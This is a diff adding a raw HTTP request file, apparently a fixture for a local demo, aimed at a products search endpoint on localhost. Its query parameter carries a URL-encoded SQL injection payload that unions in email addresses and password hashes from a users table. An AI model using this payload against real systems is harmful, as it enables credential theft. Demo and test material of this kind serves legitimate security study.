@@ -1,0 +1,4 @@
+GET /api/products?q=%27%29%20OR%201%3D1%20UNION%20SELECT%201%2Cemail%2Cpassword_hash%2C%27leak%27%2C%27leak%27%2C0%2C0%2C%27x%27%20FROM%20users-- HTTP/1.1
+Host: localhost
+Accept: application/json
+X-Demo-Gate: tessera-local-dev
